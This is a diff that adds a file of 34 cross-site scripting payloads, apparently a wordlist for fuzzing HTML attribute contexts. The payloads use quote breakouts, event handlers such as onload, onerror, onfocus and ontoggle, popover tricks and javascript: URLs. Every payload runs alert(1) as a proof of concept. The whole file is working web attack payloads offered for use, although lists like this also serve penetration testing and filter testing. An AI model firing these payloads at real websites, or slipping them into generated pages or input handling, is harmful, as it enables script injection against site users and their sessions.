@@ -1,0 +1,34 @@
+"><svg onload=alert(1)>
+"><img src=x onerror=alert(1)>
+" autofocus onfocus="alert(1)
+" onmouseover="alert(1)
+" onfocus=alert(1) autofocus="
+"><iframe src="javascript:alert(1)">
+" onpointerover="alert(1)"
+"><img src=x onerror=alert(1)//>
+"&#x3e;&#x3c;svg onload=alert(1)>
+`><svg onload=alert(1)>
+" formaction="javascript:alert(1)"
+" srcdoc="<script>alert(1)</script>"
+'><svg onload=alert(1)>
+'><img src=x onerror=alert(1)>
+' autofocus onfocus='alert(1)
+' onmouseover='alert(1)
+'><img src=x onerror=alert(1)//>
+'&#x3e;&#x3c;svg onload=alert(1)>
+' formaction='javascript:alert(1)'
+' autofocus onfocus=alert(1) x='
+' onbeforetoggle=alert(1) x='
+"><img src=x onerror=alert(1)
+"><svg onload=alert(1)
+"><svg onload=alert(1) x="
+" onformdata=alert(1) x="
+" style=content-visibility:auto oncontentvisibilityautostatechange=alert(1) x="
+" id=x popover onbeforetoggle=alert(1) x="
+" id=x popover ontoggle=alert(1) x="
+ onmouseover=alert(1) 
+ autofocus onfocus=alert(1) 
+ onbeforetoggle=alert(1) popover id=x
+><svg onload=alert(1)>
+/onmouseover=alert(1) 
+\tonpointerover=alert(1)
